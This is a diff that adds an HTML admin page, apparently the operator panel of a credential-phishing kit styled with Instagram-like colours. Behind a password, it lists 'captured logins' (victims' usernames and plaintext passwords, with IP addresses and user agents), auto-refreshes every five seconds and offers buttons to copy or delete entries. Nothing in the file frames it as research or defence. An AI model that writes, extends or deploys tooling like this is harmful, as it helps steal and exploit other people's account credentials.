@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8" />
+<title>Admin</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+  body{font-family:system-ui,Segoe UI,sans-serif;background:#fafafa;margin:0;padding:20px;color:#222}
+  h1{font-size:20px;margin:0 0 14px}
+  .bar{display:flex;gap:10px;margin-bottom:14px;flex-wrap:wrap;align-items:center}
+  button{padding:8px 12px;border:0;border-radius:6px;cursor:pointer;font-weight:600}
+  .refresh{background:#0095F6;color:#fff}
+  .clear{background:#e1306c;color:#fff}
+  .del{background:#eee;color:#c00}
+  .copy{background:#111;color:#fff;font-size:11px;padding:4px 8px}
+  table{width:100%;border-collapse:collapse;background:#fff;border:1px solid #e5e5e5;border-radius:8px;overflow:hidden;font-size:13px}
+  th,td{padding:10px;text-align:left;border-bottom:1px solid #eee;vertical-align:top}
+  th{background:#f3f3f3;font-size:12px;text-transform:uppercase}
+  .pw{cursor:pointer;font-family:ui-monospace,monospace;background:#f7f7f7;padding:2px 6px;border-radius:4px}
+  .muted{color:#888;font-size:11px;word-break:break-all}
+  .empty{padding:40px;text-align:center;color:#888}
+  #loginBox{background:#fff;border:1px solid #e5e5e5;border-radius:10px;padding:24px;max-width:320px}
+  #loginBox input{width:100%;padding:10px;border:1px solid #ccc;border-radius:6px;margin-bottom:10px;box-sizing:border-box;font-size:14px}
+  #loginBox button{background:#0095F6;color:#fff;width:100%;padding:10px}
+  #err{color:#c00;font-size:13px;min-height:18px}
+  #count{color:#888;font-size:13px}
+  .hidden{display:none}
+</style>
+</head>
+<body>
+
+<div id="loginBox">
+  <h1>Admin</h1>
+  <input id="pass" type="password" placeholder="Password" onkeydown="if(event.key==='Enter')doLogin()">
+  <div id="err"></div>
+  <button onclick="doLogin()">Enter</button>
+</div>
+
+<div id="panel" class="hidden">
+  <h1>Captured logins <span id="count"></span></h1>
+  <div class="bar">
+    <button class="refresh" onclick="load()">Refresh</button>
+    <button class="clear" onclick="clearAll()">Clear all</button>
+  </div>
+  <div id="wrap"></div>
+</div>
+
+<script>
+let PASS = "";
+
+async function doLogin() {
+  const p = document.getElementById("pass").value;
+  if (!p) return;
+  
+  // Verify password first
+  const r = await fetch("/api/entries?pass=" + encodeURIComponent(p));
+  if (r.status === 401) {
+    document.getElementById("err").textContent = "Wrong password";
+    return;
+  }
+  
+  PASS = p;
+  document.getElementById("loginBox").classList.add("hidden");
+  document.getElementById("panel").classList.remove("hidden");
+  load();
+  
+  // Auto-refresh every 5 seconds
+  setInterval(load, 5000);
+}
+
+async function load() {
+  const r = await fetch("/api/entries?pass=" + encodeURIComponent(PASS));
+  if (r.status === 401) { 
+    location.reload(); 
+    return; 
+  }
+  
+  const rows = await r.json();
+  document.getElementById("count").textContent = "(" + rows.length + ")";
+  
+  if (!rows.length) { 
+    document.getElementById("wrap").innerHTML = '<div class="empty">No captures yet.</div>'; 
+    return; 
+  }
+  
+  let html = "<table><tr><th>#</th><th>User</th><th>Pass</th><th>Time</th><th>IP / UA</th><th></th></tr>";
+  rows.forEach((e, i) => {
+    html += `<tr>
+      <td>${i + 1}</td>
+      <td>${esc(e.username)}</td>
+      <td><span class="pw" onclick="copyText('${escA(e.password)}')">${esc(e.password)}</span>
+          <button class="copy" onclick="copyText('${escA(e.username)}')">@</button></td>
+      <td>${new Date(e.time).toLocaleString()}</td>
+      <td class="muted">${esc(e.ip)}<br>${esc((e.ua || "").slice(0, 80))}</td>
+      <td><button class="del" onclick="del(${e.id})">x</button></td>
+    </tr>`;
+  });
+  document.getElementById("wrap").innerHTML = html + "</table>";
+}
+
+function esc(s){return String(s ?? "").replace(/[&<>"]/g, c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c]));}
+function escA(s){return String(s ?? "").replace(/'/g, "\\'");}
+function copyText(t){ navigator.clipboard.writeText(t); }
+async function del(id){ await fetch("/api/entries/"+id+"?pass="+encodeURIComponent(PASS), {method:"DELETE"}); load(); }
+async function clearAll(){ if(confirm("Clear all?")){ await fetch("/api/entries?pass="+encodeURIComponent(PASS), {method:"DELETE"}); load(); } }
+</script>
+</body>
+</html>
